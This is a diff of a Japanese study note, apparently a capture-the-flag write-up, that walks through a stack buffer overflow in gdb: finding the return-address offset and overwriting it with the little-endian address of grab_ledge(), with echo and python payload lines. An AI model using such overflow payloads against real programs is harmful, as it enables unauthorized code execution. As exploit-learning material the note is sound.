@@ -24,13 +24,16 @@ grab_ledge()の先頭アドレスは0x00000000004011b6とわかる。
 
 
 ```
-$ run <<< $(echo -ne "abcdefghijklmnopqrstuvwxyz0123456789"
+(gdb) run <<< $(echo -ne "abcdefghijklmnopqrstuvwxyz0123456789")
 ```
-$ run <<< $(echo -ne "123456789012ertyuzzz\xb7\x11\x40\x00\x00\x00\x00\x00")
 
-run <<< $(echo -ne "abcdefghijkl\xb7\x11\x40\x00\x00\x00\x00\x00")
+RBPはmnopqrstが格納されていることがわかるので、
+その次の8バイト分にリターンアドレスが格納されていることになる。
 
-$( python -c "print 'A'*24 + '\x67\x07\x40\x00\x00\x00\x00\x00'")
-AAAAAAAAAAAAAAAAAAAAAAAA\x90\xc1\xd0\xb7*\x7f\x00\x00P\xa8\xfa\x96\xfe\x7f\x00\x00\xb7\x11@\x00\x00\x00\x00\x00
+![[Pasted image 20220410164553.png]]
 
-
+grab_ledge()の先頭アドレスをリトルエンディアンで入力してあげればOK。
+0x00000000004011b6 = \xb6\x11\x40\x00\x00\x00\x00\x00
+```
+$ run <<< $(echo -ne "abcdefghijklmnopqrst\xb6\x11\x40\x00\x00\x00\x00\x00")
+```
